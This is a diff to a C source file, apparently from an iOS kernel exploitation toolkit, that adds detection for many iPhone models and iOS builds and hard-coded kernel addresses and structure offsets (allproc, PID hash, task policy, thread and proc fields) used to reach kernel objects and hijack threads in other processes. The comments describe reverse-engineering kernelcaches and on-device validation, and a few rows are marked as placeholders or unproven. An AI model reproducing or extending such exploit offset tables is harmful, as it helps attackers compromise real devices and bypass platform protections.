@@ -7,6 +7,13 @@
 #include <string.h>
 #include <sys/sysctl.h>
 
+extern uint64_t TerminusResolvedAllproc;
+extern uint64_t TerminusResolvedPidHashDescriptor;
+extern uint64_t TerminusResolvedPlatformTaskPolicy;
+extern uint32_t TerminusResolvedProcTaskOffset;
+extern uint32_t TerminusResolvedThreadTROOffset;
+extern uint32_t TerminusResolvedThreadROTaskOffset;
+
 /*
  * iPhone19,4 / 24A94425 only.
  *
@@ -208,6 +215,15 @@ typedef enum {
     KRWDuoRemoteCallTargetUnsupported = 0,
     KRWDuoRemoteCallTarget24A94425,
     KRWDuoRemoteCallTarget24A446,
+    KRWDuoRemoteCallTarget24B156H18,
+    KRWDuoRemoteCallTarget24A446H18,
+    KRWDuoRemoteCallTarget24B91034,
+    KRWDuoRemoteCallTarget24A446H18Phone16,
+    KRWDuoRemoteCallTarget24A446H17Phone17_5,
+    KRWDuoRemoteCallTarget24A446H17Phone17_3,
+    KRWDuoRemoteCallTarget24A446ProMax,
+    KRWDuoRemoteCallTarget24B156H18_3,
+    KRWDuoRemoteCallTarget24A446H18Phone14,
 } KRWDuoRemoteCallTarget;
 
 static inline int KRWDuoSystemValueEquals(const char *name,
@@ -229,11 +245,48 @@ static inline KRWDuoRemoteCallTarget KRWDuoRemoteCallCurrentTarget(void)
     static KRWDuoRemoteCallTarget target;
     dispatch_once(&once, ^{
         if (KRWDuoSystemValueEquals("hw.machine", "iPhone19,4") &&
-            KRWDuoSystemValueEquals("kern.osversion", "24A94425")) {
+            (KRWDuoSystemValueEquals("kern.osversion", "24A94425") ||
+             KRWDuoSystemValueEquals("kern.osversion", "24A94232"))) {
+            // The factory-preinstalled 24A94232 build shares the same
+            // xnu-13432.2.10~176 kernel and arm64e.x1 layout as 24A94425.
             target = KRWDuoRemoteCallTarget24A94425;
         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone19,2") &&
                    KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
             target = KRWDuoRemoteCallTarget24A446;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,2") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B156")) {
+            target = KRWDuoRemoteCallTarget24B156H18;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,2") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H18;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,1") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H18;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone19,4") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B91034")) {
+            target = KRWDuoRemoteCallTarget24B91034;
+        } else if ((KRWDuoSystemValueEquals("hw.machine", "iPhone16,1") ||
+                    KRWDuoSystemValueEquals("hw.machine", "iPhone16,2")) &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H18Phone16;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone17,5") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H17Phone17_5;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone17,3") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H17Phone17_3;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone19,3") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446ProMax;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,1") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B156")) {
+            target = KRWDuoRemoteCallTarget24B156H18;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,3") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24B156")) {
+            target = KRWDuoRemoteCallTarget24B156H18_3;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone14,2") &&
+                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+            target = KRWDuoRemoteCallTarget24A446H18Phone14;
         } else {
             target = KRWDuoRemoteCallTargetUnsupported;
         }
@@ -256,6 +309,317 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
             offsets.allproc = UINT64_C(0xfffffe000b7c8840);
             offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b87f948);
             offsets.platform_task_policy = UINT64_C(0xfffffe0007ee4d88);
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24B156H18) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            // Exact-build H18 layout, checked against the iPhone18,2/24B156
+            // kernelcache and validated with a UI-free getpid RemoteCall.
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffe000b7f4940);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b8ab7f8);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007eb1600);
+            // shared_region_update_task stores the 32-bit slide at +0x640
+            // on this build; the inherited +0x644 reads zero.
+            offsets.task_shared_region_slide = 0x640;
+            offsets.thread_control_port = 0x458;
+            offsets.thread_t_tro = 0x420;
+            offsets.thread_task_threads = 0x410;
+            offsets.thread_mutex_lck_mtx_data = 0x448;
+            offsets.thread_ctid = 0x4f8;
+            offsets.thread_ipc_active = 0x43b;
+            offsets.thread_ast = 0x43c;
+            offsets.thread_size = 0x5e0;
+            offsets.thread_zone_element_size = 0x7e0;
+            offsets.thread_mach_exc_os_reason = 0x3c0;
+            offsets.thread_mach_exc_type = 0x3c4;
+            offsets.thread_mach_exc_code = 0x3c8;
+            offsets.thread_mach_exc_subcode = 0x3d0;
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24A446H18) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            /* Exact H18/24A446 matches (iPhone18,1 and iPhone18,2 share
+             * this kernelcache).  proc_iterate begins at
+             * 0xfffffe000b0f9554 and loads allproc at +0xfc.  proc_find
+             * begins at 0xfffffe000b0f1bf8 and loads the PID descriptor at
+             * +0x9c.  convert_port_to_task begins at 0xfffffe000abc9328 and
+             * loads the platform policy pointer at +0x6c. */
+            offsets.allproc = UINT64_C(0xfffffe000b79c840);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b853618);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007ea1600);
+            /* Exact create-port path at 0xfffffe000abc8664 stores the
+             * authenticated type-13 thread port at +0x458.  +0x460 is the
+             * following zeroed qword pair on this H18 layout. */
+            offsets.thread_control_port = 0x458;
+            /* get_thread_ro at 0xfffffe000ac4b05c loads thread+0x420,
+             * validates tro_owner at +0, and get_threadtask loads +0x28. */
+            offsets.thread_t_tro = 0x420;
+            offsets.thread_task_threads = 0x410;
+            offsets.thread_mutex_lck_mtx_data = 0x448;
+            offsets.thread_ctid = 0x4f8;
+            offsets.thread_ipc_active = 0x43b;
+            offsets.thread_ast = 0x43c;
+            offsets.thread_size = 0x5e0;
+            offsets.thread_zone_element_size = 0x7e0;
+            /* Exact guard-delivery stores at 0xfffffe000ac23828..34. */
+            offsets.thread_mach_exc_os_reason = 0x3c0;
+            offsets.thread_mach_exc_type = 0x3c4;
+            offsets.thread_mach_exc_code = 0x3c8;
+            offsets.thread_mach_exc_subcode = 0x3d0;
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24B91034) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            // Exact iPhone19,4 / 24B91034 (iOS 27.2.1) layout, checked in its
+            // kernelcache.  The T8160 structure layout is the 24A94425 one;
+            // only these two late __DATA globals, the platform policy pointer
+            // and the task shared-region slide slot move.
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffe000b820940);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b8d7a28);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007ef0d88);
+            // shared_region_update_task stores the 32-bit slide at +0x640 on
+            // this build; the inherited +0x644 is the 27.1 slot.
+            offsets.task_shared_region_slide = 0x640;
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24A446H18Phone16) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            /* iPhone16,2 / 24A446.  The 24A446 AppleH16ANEInterface kext is
+             * the H18-layout kext shared with the iPhone18,1 port, so the H18
+             * thread geometry applies.  allproc follows the host_statistics64
+             * data window; pid_hash is the matching 24A446 data slot.
+             * platform_task_policy is still a placeholder for the kldsym
+             * resolve step and must be filled before the overlay path succeeds. */
+            offsets.allproc = UINT64_C(0xfffffff00b31da48);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00b3a4208);
+            offsets.platform_task_policy = 0;
+            /* iPhone16,2 / 24A446 proc layout (xnu-8792/modern order):
+             * p_list at 0x0 (le_next) / 0x8 (le_prev), p_pptr at 0x10,
+             * p_proc_ro at 0x18, p_ppid at 0x20, p_pgrpid at 0x28,
+             * p_pid at 0x60.  The 0x28/0x20 values in builds <= 0.3.35 were
+             * p_pgrpid/p_ppid read as pid/task.  The task is not a direct
+             * field: proc_ro->pr_task at +0x8 (or proc + proc_struct_size).
+             * proc_task is derived at runtime and installed through
+             * TerminusResolvedProcTaskOffset. */
+            /* pid hash bucket links are &proc->p_hash = proc+0xa0 in the
+             * 24A446 kernelcache (insert and traversal both use +0xa0).
+             * 0x68 was a guess and never matched. */
+            offsets.proc_pid_hash_link = 0xa0;
+            offsets.proc_pid = 0x60;
+            offsets.proc_task = 0;
+            /* task.itk_space is 0x310 in the xnu-8792/modern layout (same as
+             * 24B156 and 24A94425).  The earlier 0x5e0 came from a probe of
+             * proc+0x20, which was not a task at all. */
+            offsets.task_itk_space = 0x310;
+            if (TerminusResolvedAllproc) offsets.allproc = TerminusResolvedAllproc;
+            if (TerminusResolvedPidHashDescriptor) offsets.pid_hash_descriptor = TerminusResolvedPidHashDescriptor;
+            if (TerminusResolvedPlatformTaskPolicy) offsets.platform_task_policy = TerminusResolvedPlatformTaskPolicy;
+            /* 24A446 thread layout follows the 24B156 (iPad16,1 / A17 Pro)
+             * table: task_threads 0x400 (prev at 0x408, observed pointing at
+             * task+0x50), t_tro 0x410.  0.3.44's 0x408 "tro" was really the
+             * queue prev pointer, and 0x418 was a different pointer. */
+            offsets.thread_control_port = 0x448;
+            offsets.thread_t_tro = 0x410;
+            offsets.thread_task_threads = 0x400;
+            offsets.thread_mutex_lck_mtx_data = 0x438;
+            offsets.thread_ctid = 0x4e8;
+            offsets.thread_ipc_active = 0x42b;
+            offsets.thread_ast = 0x42c;
+            offsets.thread_size = 0x5d0;
+            offsets.thread_zone_element_size = 0x7d0;
+            offsets.thread_mach_exc_os_reason = 0x3b0;
+            offsets.thread_mach_exc_type = 0x3b4;
+            offsets.thread_mach_exc_code = 0x3b8;
+            offsets.thread_mach_exc_subcode = 0x3c0;
+        });
+        if (TerminusResolvedProcTaskOffset) {
+            offsets.proc_task = TerminusResolvedProcTaskOffset;
+        }
+        if (TerminusResolvedThreadTROOffset) {
+            offsets.thread_t_tro = TerminusResolvedThreadTROOffset;
+        }
+        if (TerminusResolvedThreadROTaskOffset) {
+            offsets.thread_ro_task = TerminusResolvedThreadROTaskOffset;
+        }
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24A446H17Phone17_5) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffff00b79c280);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00b840308);
+            offsets.platform_task_policy = 0;
+            offsets.proc_ro = 0x18;
+            offsets.proc_pid = 0x60;
+            offsets.proc_name = 0x55c;
+            offsets.proc_pid_hash_link = 0xa0;
+            offsets.proc_task = 0x768;
+            offsets.task_itk_space = 0x310;
+            offsets.task_threads = 0x50;
+            offsets.task_exc_guard = 0x614;
+            offsets.thread_control_port = 0x450;
+            offsets.thread_task_threads = 0x408;
+            offsets.thread_t_tro = 0x418;
+            offsets.thread_mutex_lck_mtx_data = 0x440;
+            offsets.thread_ctid = 0x4f0;
+            offsets.thread_ipc_active = 0x433;
+            offsets.thread_ast = 0x434;
+            offsets.thread_mach_exc_os_reason = 0x3b8;
+            offsets.thread_mach_exc_type = 0x3bc;
+            offsets.thread_mach_exc_code = 0x3c0;
+            offsets.thread_mach_exc_subcode = 0x3c8;
+        });
+        if (TerminusResolvedProcTaskOffset) offsets.proc_task = TerminusResolvedProcTaskOffset;
+        if (TerminusResolvedThreadTROOffset) offsets.thread_t_tro = TerminusResolvedThreadTROOffset;
+        if (TerminusResolvedThreadROTaskOffset) offsets.thread_ro_task = TerminusResolvedThreadROTaskOffset;
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24A446H17Phone17_3) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            /* iPhone17,3 / 24A446. The A18 structure offsets follow the
+             * hardware-validated iPhone17,5 row; allproc and the PID hash
+             * descriptor are exact for this kernelcache. The 11 allproc and
+             * 8 PID-hash code references match iPhone17,5 at a uniform
+             * -0x18000 code shift with the data globals shifted -0xc000.
+             * This row remains static-only until it is proved on hardware. */
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffff00b790280);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00b834308);
+            offsets.platform_task_policy = 0;
+            offsets.proc_ro = 0x18;
+            offsets.proc_pid = 0x60;
+            offsets.proc_name = 0x55c;
+            offsets.proc_pid_hash_link = 0xa0;
+            offsets.proc_task = 0x768;
+            offsets.task_itk_space = 0x310;
+            offsets.task_threads = 0x50;
+            offsets.task_exc_guard = 0x614;
+            offsets.thread_control_port = 0x450;
+            offsets.thread_task_threads = 0x408;
+            offsets.thread_t_tro = 0x418;
+            offsets.thread_mutex_lck_mtx_data = 0x440;
+            offsets.thread_ctid = 0x4f0;
+            offsets.thread_ipc_active = 0x433;
+            offsets.thread_ast = 0x434;
+            offsets.thread_mach_exc_os_reason = 0x3b8;
+            offsets.thread_mach_exc_type = 0x3bc;
+            offsets.thread_mach_exc_code = 0x3c0;
+            offsets.thread_mach_exc_subcode = 0x3c8;
+        });
+        if (TerminusResolvedProcTaskOffset) offsets.proc_task = TerminusResolvedProcTaskOffset;
+        if (TerminusResolvedThreadTROOffset) offsets.thread_t_tro = TerminusResolvedThreadTROOffset;
+        if (TerminusResolvedThreadROTaskOffset) offsets.thread_ro_task = TerminusResolvedThreadROTaskOffset;
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24A446ProMax) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffe000b780840);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b837948);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007ee0d88);
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24B156H18_3) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            // Exact-build layout, checked against the iPhone18,3/24B156
+            // kernelcache and validated on device.
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffe000b868940);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b91f7f8);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007ebd600);
+            // shared_region_update_task stores the 32-bit slide at +0x640
+            // on this build; the inherited +0x644 reads zero.
+            offsets.task_shared_region_slide = 0x640;
+            offsets.thread_control_port = 0x458;
+            offsets.thread_t_tro = 0x420;
+            offsets.thread_task_threads = 0x410;
+            offsets.thread_mutex_lck_mtx_data = 0x448;
+            offsets.thread_ctid = 0x4f8;
+            offsets.thread_ipc_active = 0x43b;
+            offsets.thread_ast = 0x43c;
+            offsets.thread_size = 0x5e0;
+            offsets.thread_zone_element_size = 0x7e0;
+            offsets.thread_mach_exc_os_reason = 0x3c0;
+            offsets.thread_mach_exc_type = 0x3c4;
+            offsets.thread_mach_exc_code = 0x3c8;
+            offsets.thread_mach_exc_subcode = 0x3d0;
+        });
+        return &offsets;
+    }
+    if (target == KRWDuoRemoteCallTarget24A446H18Phone14) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            /* iPhone14,2 / 24A446 (A15, T8110).  Every value below was
+             * checked in the exact kernelcache.release.iphone14 image
+             * extracted from iPhone14,2_27.0.1_24A446_Restore.ipsw
+             * (decoded SHA-256 d99b7719...):
+             *   pid_hash_descriptor: proc_find hashes p_pid at +0x60 with
+             *     0x7feb352d/0x846ca68b and loads the descriptor at
+             *     0xfffffff00adb41f8;
+             *   task_threads 0x400 / t_tro 0x410: thread_create stores the
+             *     thread_ro pointer at +0x410 and links task+0x50 with
+             *     thread+0x400/+0x408;
+             *   control_port 0x448, ipc_active 0x42b, ast 0x42c:
+             *     thread_create's PACDA store and ipc_active bit update;
+             *   ctid 0x4e8, mutex 0x438: lck_mtx fast path stores the
+             *     current thread's ctid from tpidr_el1+0x4e8 into the
+             *     target mutex at +0x438;
+             *   mach_exc 0x3b0/0x3b4/0x3b8/0x3c0: the four consecutive
+             *     stores in the guard AST path.
+             * p_comm is at +0x55c and the 32-byte p_name at +0x56d; use
+             * p_comm (always populated, 17 bytes) rather than p_name.
+             * allproc: no direct allproc consumer was found in this cache;
+             * keep it zero and use the verified PID hash path.  The
+             * by-name fallback therefore requires --rc-target-pid. */
+            offsets.allproc = 0;
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffff00adb41f8);
+            offsets.platform_task_policy = 0;
+            offsets.proc_pid_hash_link = 0xa0;
+            offsets.proc_pid = 0x60;
+            offsets.proc_name = 0x55c;
+            /* Exact build offsets for the modern proc layout. */
+            offsets.proc_task = 0x768;
+            offsets.task_itk_space = 0x310;
+            offsets.thread_control_port = 0x448;
+            offsets.thread_t_tro = 0x410;
+            offsets.thread_task_threads = 0x400;
+            offsets.thread_mutex_lck_mtx_data = 0x438;
+            offsets.thread_ctid = 0x4e8;
+            offsets.thread_ipc_active = 0x42b;
+            offsets.thread_ast = 0x42c;
+            offsets.thread_size = 0x5d0;
+            offsets.thread_zone_element_size = 0x7d0;
+            offsets.thread_mach_exc_os_reason = 0x3b0;
+            offsets.thread_mach_exc_type = 0x3b4;
+            offsets.thread_mach_exc_code = 0x3b8;
+            offsets.thread_mach_exc_subcode = 0x3c0;
         });
         return &offsets;
     }
